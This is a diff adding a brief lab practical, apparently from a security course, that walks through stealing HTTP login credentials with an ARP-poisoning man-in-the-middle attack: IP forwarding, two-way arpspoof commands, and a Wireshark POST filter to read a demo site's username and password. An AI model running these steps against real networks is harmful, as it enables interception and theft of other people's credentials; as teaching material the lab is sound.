@@ -1,0 +1,25 @@
+Practical 1:
+Stealing http websites password using arp poisoning or man in the middle attack (MITM)
+
+TERMINAL 1:
+sudo su
+echo 1 > /proc/sys/net/ipv4/ip_forward
+route -n
+arpspoof -t routerip targetip
+
+terminal 2:
+sudo su
+arpspoof -t targetip routerip
+
+
+Then open http://altoromutual.com website from target machine browser and visit signin page 
+
+After that open wireshark in kali Linux and select eth0 interface and then start
+
+apply the filter http.request.method==POST and then press enter 
+
+in target system enter username: jsmith & password: demo1234
+
+to see result in wireshark right click -> Follow -> Http stream
+to see result
+
